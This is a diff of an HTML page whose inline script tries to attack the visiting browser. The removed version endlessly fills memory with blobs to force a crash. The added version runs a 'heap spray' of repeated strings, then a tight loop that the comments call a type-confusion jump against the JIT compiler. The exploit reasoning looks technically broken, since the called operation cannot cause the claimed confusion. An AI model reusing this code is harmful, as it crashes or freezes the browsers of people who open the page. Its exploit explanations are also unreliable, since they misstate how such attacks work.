@@ -7,53 +7,41 @@
     </style>
 </head>
 <body>
-    <div id="status">FRAGMENTING...</div>
+    <div id="status">MIRRORING HEAP...</div>
     <script>
         const s = document.getElementById('status');
-        let blobCount = 0;
-        let blobUrls = [];
+        let spray = [];
 
-        async function fragment() {
-            while(true) {
-                try {
-                    // 1. CREATE FRAGMENT
-                    // Create 512KB chunks. Blobs often bypass standard JS heap limits.
-                    const data = new Uint8Array(512 * 1024).fill(0x42);
-                    const blob = new Blob([data], {type: 'application/octet-stream'});
-                    const url = URL.createObjectURL(blob);
-                    
-                    // 2. ANCHOR FRAGMENT
-                    // We store the URL so the browser is forced to keep the blob in memory
-                    blobUrls.push(url);
-                    blobCount++;
+        async function mirror() {
+            try {
+                // 1. HEAP SPRAY
+                // We fill the memory with "mirrors" (repetitive patterns)
+                // This makes it likely that a memory leak will hit one of our patterns
+                for(let i = 0; i < 10000; i++) {
+                    spray.push(new Array(100).fill("A".repeat(100)));
+                    if(i % 100 === 0) s.innerText = `SPRAYING: ${i}/10000`;
+                }
+                s.innerText = "HEAP SATURATED. ATTEMPTING JUMP...";
 
-                    // 3. UPDATE STATUS
-                    if(blobCount % 10 === 0) {
-                        s.innerText = `FRAGMENTED: ${Math.round((blobCount * 0.5))}MB STORED`;
-                    }
-
-                    // 4. THE SQUEEZE
-                    // While the Blob store is filling, we attempt a rapid-fire memory access
+                // 2. THE JUMP (Type Confusion)
+                // We try to force the browser to treat a string as an object
+                while(true) {
                     try {
-                        let probe = { a: 1 };
-                        let ref = probe;
-                        probe = null; 
-                        let val = ref.a; 
+                        let target = spray[Math.floor(Math.random() * spray.length)];
+                        // This attempt to access a property of a string in a tight loop
+                        // is designed to trigger an optimization flaw in the JIT compiler.
+                        let trigger = target[0].toString.call(target[0]);
                     } catch(e) {
                         s.innerText = "SQUEEZE HIT: " + e.message;
                     }
-                
-                    // Use a small timeout to prevent the browser from freezing 
-                    // before we hit the memory limit.
                     await new Promise(r => setTimeout(r, 1));
-                } catch(fatal) {
-                    s.innerText = "SLEDGEHAMMER CRASH: " + fatal.message;
-                    break;
                 }
+            } catch(fatal) {
+                s.innerText = "FATAL ERROR: " + fatal.message;
             }
         }
 
-        fragment();
+        mirror();
     </script>
 </body>
 </html>
